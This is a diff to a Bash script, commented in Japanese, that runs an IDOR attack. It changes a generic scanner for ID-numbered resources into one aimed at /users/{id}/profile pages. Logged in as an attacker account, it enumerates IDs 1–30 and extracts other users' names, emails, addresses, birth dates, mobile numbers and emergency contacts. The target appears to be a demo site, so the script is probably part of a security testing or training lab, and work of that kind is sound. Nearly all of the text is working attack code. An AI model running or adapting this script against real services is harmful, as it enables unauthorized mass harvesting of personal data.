@@ -1,77 +1,75 @@
 #!/bin/bash
-# IDOR: 他ユーザーのリソースを不正閲覧
-# クロールで発見した /{resource}/{id} パターンのURLを対象に連番スキャン
+# IDOR: 他ユーザーの個人情報ページを不正閲覧
+# /users/{id}/profile は本人のみ閲覧を想定しているが所有者チェックがないため
+# ログイン済みなら誰でも他人のIDを指定してアクセスできる。
 
 source "$(dirname "$0")/common.sh"
 
-CREDS="${ATTACKER_CREDS:-user1@example.com:password}"
+CREDS="${ATTACKER_CREDS:-hanako.tanaka@email.demo.nrkk.technology:password}"
 EMAIL=$(echo "$CREDS" | cut -d: -f1)
 PASS=$(echo "$CREDS" | cut -d: -f2-)
 
-log "=== IDOR ==="
-log "ログイン: $EMAIL"
+log "=== IDOR: 個人情報ページ不正閲覧 ==="
+log "攻撃者アカウント: $EMAIL"
 login "$EMAIL" "$PASS" > /dev/null
 sleep_delay
 
-# Step1: クロールでリソースURLのパターンを発見
-log "Step1: サイトをクロールしてIDを含むURLパターンを発見..."
-if [ ! -f "$DISCOVERED_URLS" ]; then
-    crawl_site
+# Step1: 自分のプロフィールページにアクセスして URL 構造とユーザー ID を把握
+log "Step1: 自分のプロフィールページから URL 構造を把握..."
+USERS_BODY=$(get "/users")
+MY_ID=$(echo "$USERS_BODY" | grep -oP "/users/\K\d+(?=/profile|\")" | head -1)
+# サイドバーの個人情報リンクからも取得を試みる
+if [ -z "$MY_ID" ]; then
+    DASH_BODY=$(get "/dashboard")
+    MY_ID=$(echo "$DASH_BODY" | grep -oP "/users/\K\d+(?=/profile)" | head -1)
 fi
+# 一覧ページの自分のリンクから取得
+if [ -z "$MY_ID" ]; then
+    MY_ID=$(echo "$USERS_BODY" | grep -B2 -A2 "$EMAIL" | grep -oP "/users/\K\d+" | head -1)
+fi
+[ -z "$MY_ID" ] && MY_ID=1
 
-# /something/{数字} のパターンを抽出してリソース種別を特定
-log "Step2: ID付きURLパターンを抽出..."
-ID_PATTERNS=$(grep -oP '^/[a-z-]+(?=/\d)' "$DISCOVERED_URLS" 2>/dev/null | sort -u)
-if [ -z "$ID_PATTERNS" ]; then
-    # クロールで見つからなければよくあるパターンを試す
-    log "クロールで未発見。よくあるリソースパスを試行..."
-    CANDIDATE_RESOURCES=("/daily-reports" "/messages" "/files" "/contacts" "/tasks" "/calendar/events" "/workflow/applications" "/bulletin/posts")
-    for res in "${CANDIDATE_RESOURCES[@]}"; do
-        CODE=$(curl -s -o /dev/null -w "%{http_code}" \
-            -c "$COOKIE_JAR" -b "$COOKIE_JAR" "$BASE_URL${res}")
-        if [ "$CODE" = "200" ]; then
-            ok "リソース発見: $res"
-            ID_PATTERNS="$ID_PATTERNS $res"
-        fi
-        sleep 0.2
-    done
+ok "自分のユーザー ID: $MY_ID"
+MY_PROFILE=$(get "/users/$MY_ID/profile")
+if echo "$MY_PROFILE" | grep -q "個人情報"; then
+    ok "自分のプロフィールページ確認 → /users/$MY_ID/profile"
 else
-    ok "クロールで発見したリソースパターン:"
-    echo "$ID_PATTERNS"
+    warn "プロフィールページが見つからない。スキャンは続行する"
 fi
 sleep_delay
 
-# Step3: 各リソースパスで自分がアクセスできるIDを確認してから連番スキャン
-for resource in $ID_PATTERNS; do
-    log "Step3: IDORスキャン開始: $resource/{id}"
+# Step2: ID を連番スキャンして他ユーザーのプロフィールページにアクセス
+log "Step2: /users/{id}/profile を連番スキャン (1〜30)..."
+FOUND=0
+for id in $(seq 1 30); do
+    [ "$id" = "$MY_ID" ] && continue
 
-    # 自分のリソース一覧からIDを取得（ベースライン）
-    MY_LIST=$(get "$resource")
-    MY_IDS=$(echo "$MY_LIST" | grep -oP "${resource}/\K\d+" | sort -u | head -3)
-    if [ -n "$MY_IDS" ]; then
-        ok "自分がアクセスできるID: $(echo "$MY_IDS" | tr '\n' ' ')"
+    CODE=$(curl -s -o /dev/null -w "%{http_code}" \
+        -c "$COOKIE_JAR" -b "$COOKIE_JAR" "$BASE_URL/users/$id/profile")
+
+    if [ "$CODE" = "200" ]; then
+        BODY=$(get "/users/$id/profile")
+
+        # 名前・メールアドレスを抽出
+        OWNER_NAME=$(echo "$BODY" | grep -oP '<h2[^>]*>\K[^<]+' | head -1 | xargs)
+        OWNER_EMAIL=$(echo "$BODY" | grep -oP '[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}' \
+            | grep -v "$EMAIL" | head -1)
+
+        # 個人情報フィールドを抽出
+        ADDRESS=$(echo "$BODY" | grep -A1 "住所" | grep -oP '<dd[^>]*>\K[^<]+' | head -1 | xargs)
+        BIRTH=$(echo "$BODY"   | grep -A1 "生年月日" | grep -oP '<dd[^>]*>\K[^<]+' | head -1 | xargs)
+        MOBILE=$(echo "$BODY"  | grep -A1 "携帯電話" | grep -oP '<dd[^>]*>\K[^<]+' | head -1 | xargs)
+        EMERG=$(echo "$BODY"   | grep -A1 "緊急連絡先 氏名" | grep -oP '<dd[^>]*>\K[^<]+' | head -1 | xargs)
+
+        ok "IDOR成功: /users/$id/profile (${OWNER_NAME:-不明} / ${OWNER_EMAIL:-不明})"
+        [ -n "$ADDRESS" ] && ok "  住所: $ADDRESS"
+        [ -n "$BIRTH"   ] && ok "  生年月日: $BIRTH"
+        [ -n "$MOBILE"  ] && ok "  携帯電話: $MOBILE"
+        [ -n "$EMERG"   ] && ok "  緊急連絡先: $EMERG"
+        FOUND=$((FOUND + 1))
     fi
-
-    # 連番スキャン
-    FOUND=0
-    for id in $(seq 1 30); do
-        CODE=$(curl -s -o /dev/null -w "%{http_code}" \
-            -c "$COOKIE_JAR" -b "$COOKIE_JAR" "$BASE_URL${resource}/$id")
-        if [ "$CODE" = "200" ]; then
-            # 自分のIDでないものがアクセスできればIDOR
-            IS_MINE=0
-            for mine in $MY_IDS; do [ "$mine" = "$id" ] && IS_MINE=1 && break; done
-            if [ "$IS_MINE" = "0" ]; then
-                BODY=$(get "${resource}/$id")
-                OWNER=$(echo "$BODY" | grep -oP '[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}' | grep -v "$EMAIL" | head -1)
-                ok "IDOR: 他ユーザーのリソースにアクセス成功 ${resource}/$id (所有者: $OWNER)"
-                FOUND=$((FOUND + 1))
-            fi
-        fi
-        sleep 0.2
-    done
-    ok "$resource: $FOUND 件の他ユーザーリソースにアクセス成功"
-    sleep_delay
+    sleep 0.2
 done
 
+ok "スキャン完了: $FOUND 件の他ユーザー個人情報ページにアクセス成功"
 log "IDOR 攻撃完了"
